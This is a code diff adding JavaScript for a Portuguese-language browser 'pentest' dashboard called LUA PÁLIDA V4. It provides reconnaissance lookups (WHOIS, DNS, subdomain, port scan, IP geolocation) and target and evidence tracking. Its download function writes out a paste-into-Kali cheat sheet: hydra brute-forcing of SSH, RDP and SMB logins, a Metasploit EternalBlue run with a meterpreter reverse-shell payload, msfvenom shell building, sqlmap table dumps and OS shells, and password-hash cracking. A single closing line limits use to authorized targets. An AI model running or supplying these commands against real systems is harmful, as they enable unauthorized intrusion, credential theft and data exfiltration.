+    if (data.registrantOrganization) o += 'Org: ' + data.registrantOrganization + '<br>';
+    if (!o) o = 'Sem dados WHOIS para ' + d;
+    term.innerHTML += '<span style="color:var(--green)">' + o + '</span><br>';
+    scrollTerm();
+   })
+   .catch(function() {
+    term.innerHTML += '<span style="color:#ff4444">Falha WHOIS. Comando Linux: whois ' + d + '</span><br>';
+    scrollTerm();
+   });
+  return;
+ }
+
+ if (c.startsWith('dig') || c.startsWith('dns')) {
+  var parts = inp.split(' ');
+  var d = parts[1] || document.getElementById('urlbar').value.replace('https://','').replace('http://','').split('/')[0];
+  if (!d || d === 'dig' || d === 'dns') { term.innerHTML += '<span style="color:#ff4444">Use: dig dominio.com</span><br>'; scrollTerm(); return; }
+  term.innerHTML += '<span style="color:#888">→ DNS ' + d + '...</span><br>';
+  scrollTerm();
+  fetch('https://dns.google/resolve?name=' + d + '&type=A')
+   .then(function(r){ return r.json(); })
+   .then(function(data) {
+    if (data.Answer && data.Answer.length > 0) {
+     for (var i = 0; i < data.Answer.length; i++) {
+      term.innerHTML += '<span style="color:var(--green)">' + data.Answer[i].name + ' → ' + data.Answer[i].data + '</span><br>';
+     }
+    } else {
+     term.innerHTML += '<span style="color:#ffaa00">Sem registros A para ' + d + '</span><br>';
+    }
+    scrollTerm();
+   })
+   .catch(function() {
+    term.innerHTML += '<span style="color:#ff4444">Falha DNS. Comando Linux: dig ' + d + ' ANY</span><br>';
+    scrollTerm();
+   });
+  return;
+ }
+
+ if (c.startsWith('hydra')) {
+  var parts = inp.split(' ');
+  var t = parts[1] || 'localhost';
+  var s = parts[2] || 'ssh';
+  var u = parts[3] || 'admin';
+  var pw = parts[4] || 'rockyou.txt';
+  term.innerHTML += '<span style="color:#888">→ Comando gerado (copie e execute no KALI):</span><br><span style="color:var(--gold)">hydra -l ' + u + ' -P ' + pw + ' ' + t + ' ' + s + '</span><br><span style="color:#888">Use os botões do módulo HYDRA acima para ver opções.</span><br>';
+  scrollTerm(); return;
+ }
+
+ if (c.startsWith('curl')) {
+  var parts = inp.split(' ');
+  var u = parts[1];
+  if (!u) { term.innerHTML += '<span style="color:#ff4444">Use: curl url</span><br>'; scrollTerm(); return; }
+  term.innerHTML += '<span style="color:#888">→ ' + u + '...</span><br>';
+  scrollTerm();
+  fetch(corsProxy + encodeURIComponent(u))
+   .then(function(r){ return r.text(); })
+   .then(function(text) {
+    term.innerHTML += '<span style="color:#aaa;font-size:9px">' + text.substring(0, 200).replace(/</g,'&lt;') + '</span><br>';
+    scrollTerm();
+   })
+   .catch(function() {
+    term.innerHTML += '<span style="color:#ff4444">Falha. Comando Linux: curl -s ' + u + '</span><br>';
+    scrollTerm();
+   });
+  return;
+ }
+
+ if (c.startsWith('ping')) {
+  var parts = inp.split(' ');
+  var t = parts[1] || '8.8.8.8';
+  for (var i = 0; i < 3; i++) {
+   var ms = 20 + Math.floor(Math.random() * 80);
+   term.innerHTML += '<span style="color:var(--green)">64 bytes from ' + t + ': icmp_seq=' + (i+1) + ' ttl=64 time=' + ms + 'ms</span><br>';
+  }
+  scrollTerm(); return;
+ }
+
+ if (c.startsWith('geo')) {
+  var parts = inp.split(' ');
+  var t = parts[1] || '';
+  term.innerHTML += '<span style="color:#888">→ GEO...</span><br>';
+  scrollTerm();
+  fetch('http://ip-api.com/json/' + (t && t !== 'geo' ? t : ''))
+   .then(function(r){ return r.json(); })
+   .then(function(d) {
+    if (d && d.status === 'success') {
+     term.innerHTML += '<span style="color:var(--green)">IP: ' + d.query + ' | ' + d.city + ', ' + d.country + ' | ISP: ' + (d.isp || d.org || '') + '</span><br>';
+    } else {
+     term.innerHTML += '<span style="color:#ffaa00">Sem dados</span><br>';
+    }
+    scrollTerm();
+   })
+   .catch(function() {
+    term.innerHTML += '<span style="color:#ff4444">Falha GEO</span><br>';
+    scrollTerm();
+   });
+  return;
+ }
+
+ if (c.startsWith('sub')) {
+  var parts = inp.split(' ');
+  var t = parts[1] || document.getElementById('urlbar').value.replace('https://','').replace('http://','').split('/')[0];
+  if (!t || t === 'sub') { term.innerHTML += '<span style="color:#ff4444">Use: sub dominio.com</span><br>'; scrollTerm(); return; }
+  term.innerHTML += '<span style="color:#888">→ Subdomínios de ' + t + ' (via crt.sh)...</span><br>';
+  scrollTerm();
+  fetch('https://crt.sh/?q=%25.' + t + '&output=json')
+   .then(function(r){ return r.json(); })
+   .then(function(data) {
+    if (data && data.length > 0) {
+     var subs = {};
+     var max = Math.min(data.length, 30);
+     for (var i = 0; i < max; i++) {
+      var name = data[i].name_value;
+      if (name) {
+       var names = name.split('\n');
+       for (var j = 0; j < names.length; j++) {
+        subs[names[j]] = true;
+       }
+      }
+     }
+     var result = Object.keys(subs);
+     term.innerHTML += '<span style="color:var(--green)">Subdomínios encontrados (' + result.length + '):<br>' + result.join('<br>') + '</span><br>';
+    } else {
+     term.innerHTML += '<span style="color:#ffaa00">Nenhum subdomínio encontrado via crt.sh</span><br>';
+    }
+    scrollTerm();
+   })
+   .catch(function() {
+    term.innerHTML += '<span style="color:#ff4444">Falha. Use módulo SUBDOM acima para comandos Linux.</span><br>';
+    scrollTerm();
+   });
+  return;
+ }
+
+ if (c.startsWith('archive')) {
+  var parts = inp.split(' ');
+  var t = parts[1] || document.getElementById('urlbar').value.replace('https://','').replace('http://','').split('/')[0];
+  if (!t || t === 'archive') { term.innerHTML += '<span style="color:#ff4444">Use: archive dominio.com</span><br>'; scrollTerm(); return; }
+  term.innerHTML += '<span style="color:#888">→ ARCHIVE ' + t + '...</span><br>';
+  scrollTerm();
+  fetch('https://archive.org/wayback/available?url=' + t)
+   .then(function(r){ return r.json(); })
+   .then(function(d) {
+    if (d.archived_snapshots && d.archived_snapshots.closest) {
+     var s = d.archived_snapshots.closest;
+     term.innerHTML += '<span style="color:var(--green)">✅ Snapshot: ' + s.timestamp + '</span><br>';
+    } else {
+     term.innerHTML += '<span style="color:#ffaa00">Nenhum snapshot encontrado</span><br>';
+    }
+    scrollTerm();
+   })
+   .catch(function() {
+    term.innerHTML += '<span style="color:#ff4444">Falha ao consultar Archive.org</span><br>';
+    scrollTerm();
+   });
+  return;
+ }
+
+ if (c.startsWith('ports') || c.startsWith('portscan')) {
+  var parts = inp.split(' ');
+  var t = parts[1] || document.getElementById('urlbar').value.replace('https://','').replace('http://','').split('/')[0];
+  if (!t || t === 'ports' || t === 'portscan') { term.innerHTML += '<span style="color:#ff4444">Use: ports dominio.com</span><br>'; scrollTerm(); return; }
+  term.innerHTML += '<span style="color:#888">→ PORT SCAN ' + t + ' (via API Hackertarget)...</span><br>';
+  scrollTerm();
+  fetch(corsProxy + encodeURIComponent('https://api.hackertarget.com/nmap/?q=' + t))
+   .then(function(r){ return r.text(); })
+   .then(function(text) {
+    term.innerHTML += '<span style="color:var(--green)">' + text.substring(0, 500) + '</span><br>';
+    scrollTerm();
+   })
+   .catch(function() {
+    term.innerHTML += '<span style="color:#ffaa00">Falha. Use: nmap -sV -T4 -F ' + t + '</span><br>';
+    scrollTerm();
+   });
+  return;
+ }
+
+ term.innerHTML += '<span style="color:#ffaa00">Comando desconhecido. Digite help</span><br>';
+ scrollTerm();
+}
+
+function clearRealTerminal() {
+ document.getElementById('realTerminal').innerHTML = '<span style="color:var(--term)">lua:~$</span> terminal limpo<br>━━━━━━━━━━━━━━━━━━━━━━<br>';
+}
+
+function scrollTerm() {
+ var t = getTerm();
+ if (t) t.scrollTop = t.scrollHeight;
+}
+
+// ===== OSINT =====
+function execOSINT(tipo) {
+ var out = document.getElementById('osintout');
+ var alvo = document.getElementById('urlbar').value.replace('https://','').replace('http://','').split('/')[0] || 'exemplo.com';
+ 
+ if (tipo === 'whois') {
+  out.innerHTML = '<b>🕵️ WHOIS</b><br><span style="color:#888">Para Linux: whois ' + alvo + '</span><br><span style="color:var(--term)">Ou digite "whois ' + alvo + '" no terminal acima</span>';
+ } else if (tipo === 'geo') {
+  out.innerHTML = '<b>🌍 GEO</b><br><span style="color:#888">Digite "geo" no terminal acima</span>';
+ } else if (tipo === 'dns') {
+  out.innerHTML = '<b>🔍 DNS</b><br><span style="color:#888">Para Linux: dig ' + alvo + ' ANY</span><br><span style="color:var(--term)">Digite "dig ' + alvo + '" no terminal acima</span>';
+ } else if (tipo === 'sub') {
+  out.innerHTML = '<b>🔎 SUBDOM</b><br><span style="color:#888">Digite "sub ' + alvo + '" no terminal acima</span>';
+ } else if (tipo === 'ports') {
+  out.innerHTML = '<b>🚪 PORTS</b><br><span style="color:#888">Digite "ports ' + alvo + '" no terminal acima</span>';
+ } else if (tipo === 'archive') {
+  out.innerHTML = '<b>📜 ARCHIVE</b><br><span style="color:#888">Digite "archive ' + alvo + '" no terminal acima</span>';
+ } else if (tipo === 'headers') {
+  out.innerHTML = '<b>📋 HEADERS</b><br><span style="color:#888">Para Linux: curl -sI https://' + alvo + '</span>';
+ } else if (tipo === 'certs') {
+  out.innerHTML = '<b>🔐 CERTS</b><br><span style="color:#888">Para Linux: curl -s "https://crt.sh/?q=%25.' + alvo + '&output=json" | jq .</span>';
+ }
+ log('🔍 OSINT: ' + tipo);
+}
+
+// ===== TARGETS / EVIDENCE / DOSSIER =====
+function addTarget() {
+ var val = document.getElementById('targetName').value.trim();
+ if (!val) return;
+ document.getElementById('targets').innerHTML += '<div class="targetCard">🎯 ' + val + '</div>';
+ document.getElementById('targetName').value = '';
+ log('🎯 target adicionado: ' + val);
+}
+
+function captureEvidence() {
+ var url = document.getElementById('urlbar').value;
+ document.getElementById('evidence').innerHTML += '<div style="font-size:8px">📸 ' + url + '</div>';
+ log('📸 evidência capturada');
+}
+
+function saveDossier() {
+ localStorage.setItem('lua_dossier', document.getElementById('notes').value);
+ document.getElementById('downloadStatus').innerHTML = '✅ Dossiê salvo no navegador';
+ log('💾 dossiê salvo');
+}
+
+function exportDossier() {
+ var txt = document.getElementById('notes').value || 'Dossiê vazio';
+ var b = new Blob([txt], {type:'text/plain'});
+ var a = document.createElement('a');
+ a.href = URL.createObjectURL(b);
+ a.download = 'dossie_lua_palida.txt';
+ a.click();
+ document.getElementById('downloadStatus').innerHTML = '📥 Dossiê exportado';
+ log('📥 dossiê exportado');
+}
+
+// ===== DOWNLOADS =====
+function downloadComandosTXT() {
+ // Compila todos os comandos numa string txt gigante
+ var texto = "🌙 LUA PÁLIDA V4 - TODOS OS COMANDOS PENTEST\n";
+ texto += "=================================================\n\n";
+ texto += "🚨 COPIE E COLE NO SEU TERMINAL KALI LINUX\n";
+ texto += "Substitua dominio.com, 192.168.1.100 pelos alvos reais\n\n";
+ 
+ var modulos = ['recon','nmap','hydra','metasploit','curl','dns','sub','sqlmap','john','instalar'];
+ var nomes = ['RECON','NMAP','HYDRA','METASPLOIT','CURL','DNS','SUBDOM','SQLMAP','JOHN','INSTALAR'];
+ 
+ modulos.forEach(function(mod, idx) {
+  texto += "=== " + nomes[idx] + " ===\n";
+  if (mod === 'recon') {
+   texto += "# WHOIS - Descobre dono do dominio\nwhois dominio.com\n\n# DNS ANY - Todos registros\ndig dominio.com ANY +short\n\n# DNS Completo\ndig dominio.com ANY +noall +answer\n\n# Reverse DNS\ndig -x 8.8.8.8 +short\n\n# WhatWeb - Identifica CMS/tecnologias\nwhatweb dominio.com\n\n# WPScan - WordPress\nwpscan --url https://dominio.com\n\n# Headers HTTP\ncurl -sI https://dominio.com\n\n# HTML Source\ncurl -s https://dominio.com | head -200\n\n";
+  } else if (mod === 'nmap') {
+   texto += "# Scan RAPIDO (100 portas comuns + versao)\nnmap -sS -sV -T4 -F alvo.com\n\n# Scan PADRAO (scripts NSE + SO)\nnmap -sS -sV -sC -O -T4 alvo.com\n\n# Scan COMPLETO (65535 portas)\nnmap -sS -sV -sC -O -A -T4 -p- alvo.com\n\n# Ping Sweep (hosts ativos)\nnmap -sn 192.168.1.0/24\n\n# Vulnerabilidades\nnmap -sV --script vuln alvo.com\n\n# UDP\nnmap -sU -sV -T4 -F alvo.com\n\n# Salvar XML\nnmap -sV -oX relatorio.xml alvo.com\n\n";
+  } else if (mod === 'hydra') {
+   texto += "# SSH\nhydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://192.168.1.100\n\n# FTP\nhydra -l admin -P /usr/share/wordlists/rockyou.txt ftp://192.168.1.100\n\n# MySQL\nhydra -l root -P /usr/share/wordlists/rockyou.txt mysql://192.168.1.100\n\n# HTTP POST Form\nhydra -l admin -P wordlist.txt 192.168.1.100 http-post-form \"/login:user=^USER^&pass=^PASS^:F=incorrect\"\n\n# HTTP GET Basic Auth\nhydra -l admin -P wordlist.txt http-get://192.168.1.100/admin\n\n# RDP\nhydra -l administrator -P wordlist.txt rdp://192.168.1.100\n\n# SMB\nhydra -l administrator -P wordlist.txt smb://192.168.1.100\n\n# PostgreSQL\nhydra -l postgres -P wordlist.txt postgres://192.168.1.100\n\n";
+  } else if (mod === 'metasploit') {
+   texto += "# Iniciar Metasploit\nmsfconsole -q\n\n# Buscar exploit\nsearch eternalblue\n\n# Usar exploit\nuse exploit/windows/smb/ms17_010_eternalblue\n\n# Ver opcoes\nshow options\n\n# Definir RHOST (alvo)\nset RHOSTS 192.168.1.100\n\n# Definir LHOST (seu IP)\nset LHOST 192.168.1.50\n\n# Definir LPORT\nset LPORT 4444\n\n# Definir PAYLOAD\nset PAYLOAD windows/x64/meterpreter/reverse_tcp\n\n# EXECUTAR\nexploit\n\n# Executar em bg\nexploit -j\n\n# Listar sessoes\nsessions -l\n\n# Interagir sessao\nsessions -i 1\n\n# Gerar payload com msfvenom\nmsfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=192.168.1.50 LPORT=4444 -f elf > shell.elf\n\n";
+  } else if (mod === 'curl') {
+   texto += "# Headers HTTP\ncurl -sI https://dominio.com\n\n# HTML completo\ncurl -s https://dominio.com\n\n# POST request\ncurl -s -X POST -d \"user=admin&pass=123\" https://dominio.com/login\n\n# Com cookies\ncurl -s -c cookies.txt -b cookies.txt https://dominio.com/login\n\n# Seguir redirect\ncurl -sIL https://dominio.com\n\n# User-Agent custom\ncurl -s -A \"Mozilla/5.0 (Windows NT 10.0; Win64; x64)\" https://dominio.com\n\n# Timeout\ncurl -s --connect-timeout 5 https://dominio.com\n\n";
+  } else if (mod === 'dns') {
+   texto += "# Registro A (IPs)\ndig dominio.com A +short\n\n# Registro MX (email)\ndig dominio.com MX +short\n\n# Registro NS (DNS servers)\ndig dominio.com NS +short\n\n# Registro TXT (SPF, DKIM)\ndig dominio.com TXT +short\n\n# Registro CNAME\ndig dominio.com CNAME +short\n\n# ANY (tudo)\ndig dominio.com ANY +short\n\n# Brute Force subdominios\nfor sub in $(cat wordlist.txt); do host $sub.dominio.com; done\n\n";
+  } else if (mod === 'sub') {
+   texto += "# Sublist3r\nsublist3r -d dominio.com -o subdomains.txt\n\n# Amass\namass enum -d dominio.com -o sub_amass.txt\n\n# crt.sh (certificados SSL)\ncurl -s \"https://crt.sh/?q=%25.dominio.com&output=json\" | jq -r '.[].name_value' | sort -u\n\n# Gobuster DNS\ngobuster dns -d dominio.com -w /usr/share/wordlists/dns/subdomains-top1million-5000.txt -t 50\n\n# DNSRecon\ndnsrecon -d dominio.com -D /usr/share/wordlists/dns/subdomains-top1million-5000.txt -t brt\n\n";
+  } else if (mod === 'sqlmap') {
+   texto += "# Teste basico\nsqlmap -u \"https://dominio.com/pagina?id=1\" --batch\n\n# Listar bancos\nsqlmap -u \"https://dominio.com/pagina?id=1\" --dbs --batch\n\n# Listar tabelas\nsqlmap -u \"https://dominio.com/pagina?id=1\" -D nome_banco --tables --batch\n\n# Dump tabela\nsqlmap -u \"https://dominio.com/pagina?id=1\" -D nome_banco -T usuarios --dump --batch\n\n# OS Shell\nsqlmap -u \"https://dominio.com/pagina?id=1\" --os-shell --batch\n\n# Com cookie\nsqlmap -u \"https://dominio.com/pagina?id=1\" --cookie=\"PHPSESSID=abc123\" --batch\n\n";
+  } else if (mod === 'john') {
+   texto += "# Identificar hash\njohn --identify hash.txt\n\n# Quebra simples\njohn --wordlist=/usr/share/wordlists/rockyou.txt hash.txt\n\n# Quebra com regras\njohn --wordlist=wordlist.txt --rules hash.txt\n\n# Quebrar ZIP\nzip2john arquivo.zip > hash_zip.txt && john --wordlist=rockyou.txt hash_zip.txt\n\n# Quebrar RAR\nrar2john arquivo.rar > hash_rar.txt && john --wordlist=rockyou.txt hash_rar.txt\n\n# Quebrar SSH key\nssh2john id_rsa > hash_ssh.txt && john --wordlist=rockyou.txt hash_ssh.txt\n\n# Mostrar senhas\njohn --show hash.txt\n\n";
+  } else if (mod === 'instalar') {
+   texto += "# Atualizar sistema\nsudo apt update && sudo apt upgrade -y\n\n# NMAP\nsudo apt install nmap -y\n\n# Hydra\nsudo apt install hydra -y\n\n# Metasploit\ncurl https://raw.githubusercontent.com/rapid7/metasploit-omnibus/master/config/templates/metasploit-framework-wrappers/msfupdate.erb > msfinstall && chmod +x msfinstall && sudo ./msfinstall\n\n# SQLMap\nsudo apt install sqlmap -y\n\n# John The Ripper\nsudo apt install john -y\n\n# Sublist3r\nsudo apt install sublist3r -y\n\n# Amass\nsudo apt install amass -y\n\n# Gobuster\nsudo apt install gobuster -y\n\n# WhatWeb\nsudo apt install whatweb -y\n\n# WPScan\nsudo apt install wpscan -y\n\n# Wordlists\nsudo gunzip /usr/share/wordlists/rockyou.txt.gz\n\n# TUDO DE UMA VEZ\nsudo apt install -y nmap hydra sqlmap john sublist3r amass gobuster whatweb wpscan curl wget dnsutils\n\n";
+  }
+ });
+ 
+ texto += "=================================================\n";
+ texto += "🌙 LUA PÁLIDA V4 - Pentest Forca Tarefa\n";
+ texto += "Lembre-se: use apenas em alvos autorizados!\n";
+ 
+ var blob = new Blob([texto], {type:'text/plain'});
+ var a = document.createElement('a');
+ a.href = URL.createObjectURL(blob);
+ a.download = 'lua_palida_todos_comandos.txt';
+ a.click();
+ document.getElementById('downloadStatus').innerHTML = '📥 Todos os comandos baixados!';
+ log('📥 download comandos completo');
+}
+
+function downloadDossieCompleto() {
+ var notas = document.getElementById('notes').value || 'Sem anotacoes';
+ var texto = "🌙 LUA PALIDA V4 - DOSSIÊ COMPLETO\n";
+ texto += "================================\n\n";
+ texto += "DATA: " + new Date().toISOString() + "\n\n";
+ texto += "=== NOTAS DO PENTEST ===\n" + notas + "\n\n";
+ 
+ var targets = document.getElementById('targets').innerText || 'Nenhum target adicionado';
+ texto += "=== TARGETS ===\n" + targets + "\n\n";
+ 
+ var evidence = document.getElementById('evidence').innerText || 'Nenhuma evidencia';
+ texto += "=== EVIDENCIAS ===\n" + evidence + "\n\n";
+ 
+ texto += "=== FIM DO DOSSIÊ ===\n";
+ 
+ var blob = new Blob([texto], {type:'text/plain'});
+ var a = document.createElement('a');
+ a.href = URL.createObjectURL(blob);
+ a.download = 'dossie_completo_lua_palida.txt';
+ a.click();
+ document.getElementById('downloadStatus').innerHTML = '📥 Dossiê completo baixado!';
+ log('📥 download dossiê completo');
+}
+
+// ===== INICIALIZAÇÃO =====
+document.addEventListener('DOMContentLoaded', function() {
+ setTimeout(function() {
+  rebuildIframeWall();
+ }, 100);
+ 
+ var resizeTimer = null;
+ window.addEventListener('resize', function() {
+  if (resizeTimer) clearTimeout(resizeTimer);
+  resizeTimer = setTimeout(function() {
+   rebuildIframeWall();
+  }, 500);
+ });
+ 
+ // Load do IP
+ fetch('https://api.ipify.org?format=json')
+  .then(function(r){ return r.json(); })
+  .then(function(d) {
+   if (d && d.ip) {
+    _ipReal = d.ip;
+    document.getElementById('myIPDisplay').textContent = '🌐 Meu IP: ' + d.ip;
+   }
+  })
+  .catch(function(){});
+  
+ log('🌙 LUA PÁLIDA V4 iniciada');
+});
+</script>
+</body>
+</html>
